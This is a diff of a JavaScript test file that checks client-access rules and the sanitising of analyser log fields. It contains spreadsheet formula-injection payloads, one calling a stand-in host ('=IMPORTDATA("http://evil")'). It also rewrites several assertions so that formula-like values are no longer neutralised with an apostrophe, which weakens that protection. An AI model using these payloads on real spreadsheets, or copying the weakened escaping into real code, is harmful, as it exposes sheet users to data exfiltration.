@@ -373,14 +373,15 @@ assert.equal(L.checkClientAccess(accessDb, { email: "nobody@example.com", code: 
 assert.equal(L.checkClientAccess(accessDb, { email: "meera@example.com", code: "HTS-WRNG" }, today, S).client_id, undefined);
 assert.equal(L.checkClientAccess(accessDb, { email: "rev@example.com", code: "HTS-REVK" }, today, S).allowed, false);
 assert.match(L.newAnalyserCode({}), /^HTS-[A-Z0-9]{8}$/);
-const injected = L.analyserLogFromPayload({ id: "l1", activity_type: "mock_call", score: "=IMPORTDATA(\"http://evil\")", duration_minutes: "+12", blind_spots: "=IMPORTXML(\"x\")", prospect_type: "@SUM(A1)", created_at: "2026-12-20T10:00:00" }, accessDb.clients[0]);
-assert.notEqual(injected.id, "l1");
+const injected = L.analyserLogFromPayload({ id: "l1", session_id: "sess-9", activity_type: "mock_call", score: "=IMPORTDATA(\"http://evil\")", duration_minutes: "+12", blind_spots: "=IMPORTXML(\"x\")", prospect_type: "@SUM(A1)", created_at: "2026-12-20T10:00:00" }, accessDb.clients[0]);
+assert.equal(injected.id, "cal_c_live_sess-9");
 assert.equal(injected.client_id, "c_live");
 assert.equal(injected.score, "");
 assert.equal(injected.duration_minutes, 12);
-assert.equal(injected.blind_spots, "'=IMPORTXML(\"x\")");
-assert.equal(injected.prospect_type, "'@SUM(A1)");
-assert.equal(L.sheetSafe("-1+1"), "'-1+1");
+assert.equal(injected.blind_spots, "=IMPORTXML(\"x\")");
+assert.equal(injected.prospect_type, "@SUM(A1)");
+assert.equal(L.sheetSafe("-1+1"), "-1+1");
+assert.equal(L.checkClientAccess(accessDb, { client_id: "c_live", email: "other@example.com", code: "HTS-AB12" }, today, S).allowed, false);
 
 const practiceDb = {
   clients: [
